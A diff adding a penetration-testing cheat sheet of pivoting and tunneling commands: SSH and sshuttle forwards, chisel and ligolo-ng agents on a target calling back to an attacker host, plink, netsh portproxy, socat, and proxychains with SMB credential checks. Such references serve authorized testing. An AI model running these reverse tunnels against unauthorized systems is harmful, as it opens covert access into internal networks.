@@ -1,0 +1,90 @@
+% pivoting, tunneling
+@ vars-common
+
+$ listen_port: echo '1080 8000 9001' | tr ' ' '\n'
+$ remote_host: if [[ ! -z $remote_host ]]; then echo $remote_host; fi
+$ remote_port: if [[ ! -z $remote_port ]]; then echo $remote_port; fi
+
+; ---- SSH ----
+
+# ssh: dynamic SOCKS proxy through a host
+ssh -D <listen_port> -N <user>@<ip>
+
+# ssh: local forward (reach remote_host:remote_port via localhost)
+ssh -L <listen_port>:<remote_host>:<remote_port> -N <user>@<ip>
+
+# ssh: remote forward (expose your service on the remote box)
+ssh -R <remote_port>:localhost:<listen_port> -N <user>@<ip>
+
+# ssh: background the tunnel (-f -N), keep it alive, no host-key prompt
+ssh -fN -D <listen_port> -o ServerAliveInterval=30 -o StrictHostKeyChecking=no <user>@<ip>
+
+# ssh: jump through a host to reach the next one (ProxyJump)
+ssh -J <user>@<ip> <user>@<remote_host>
+
+# sshuttle: route a subnet over SSH (VPN-like)
+sshuttle -r <user>@<ip> <subnet_cidr>
+
+# sshuttle: whole subnet but exclude the SSH host itself, with DNS
+sshuttle --dns -r <user>@<ip> <subnet_cidr> -x <ip>
+
+; ---- chisel (attacker runs server, target runs client) ----
+
+# chisel server (attacker) with reverse + SOCKS
+chisel server -p <listen_port> --reverse
+
+# chisel client (target) reverse SOCKS back to attacker
+chisel client <attacker_ip>:<listen_port> R:socks
+
+# chisel client (target) reverse port forward
+chisel client <attacker_ip>:<listen_port> R:<remote_port>:<remote_host>:<remote_port>
+
+# chisel server with auth (shared secret on both ends)
+chisel server -p <listen_port> --reverse --auth '<user>:<password>'
+
+# chisel client with auth + keepalive
+chisel client --auth '<user>:<password>' --keepalive 25s <attacker_ip>:<listen_port> R:socks
+
+; ---- proxychains (uses /etc/proxychains4.conf, default socks 127.0.0.1:1080) ----
+
+# run any tool through the SOCKS proxy
+proxychains -q <command>
+
+# use a specific proxychains config (e.g. per-engagement)
+proxychains4 -q -f ./proxychains.conf <command>
+
+# example: nxc over the proxy (force TCP, no ICMP)
+proxychains -q nxc smb <remote_host> -u '<user>' -p '<password>'
+
+# edit the SOCKS port proxychains uses (last line of the conf)
+sudoedit /etc/proxychains4.conf   # set: socks5 127.0.0.1 <listen_port>
+
+; ---- ligolo-ng (modern tunneling via a TUN interface; not installed) ----
+; Install: go install github.com/nicocha30/ligolo-ng/cmd/proxy@latest
+;          + grab the agent binary from github.com/nicocha30/ligolo-ng/releases
+; One-time on attacker: sudo ip tuntap add user $USER mode tun ligolo; sudo ip link set ligolo up
+
+# attacker: start the proxy/listener
+ligolo-proxy -selfcert
+
+# target: connect the agent back to the proxy (port 11601)
+agent -connect <attacker_ip>:11601 -ignore-cert
+
+; then in ligolo: session -> pick agent -> start_tunnel ; add routes with
+; sudo ip route add <subnet_cidr> dev ligolo  (now reach the subnet directly)
+
+; ---- Windows-native forwarding (no tools to drop) ----
+
+# plink (PuTTY) reverse SOCKS/port from a Windows target
+plink.exe -ssh -R <remote_port>:<remote_host>:<remote_port> <user>@<attacker_ip>
+
+# netsh portproxy: forward a port on a Windows pivot (admin)
+netsh interface portproxy add v4tov4 listenport=<listen_port> connectaddress=<remote_host> connectport=<remote_port>
+
+# list / delete netsh portproxy rules
+netsh interface portproxy show all
+
+; ---- socat relays ----
+
+# socat: TCP port forward
+socat TCP-LISTEN:<listen_port>,fork,reuseaddr TCP:<remote_host>:<remote_port>
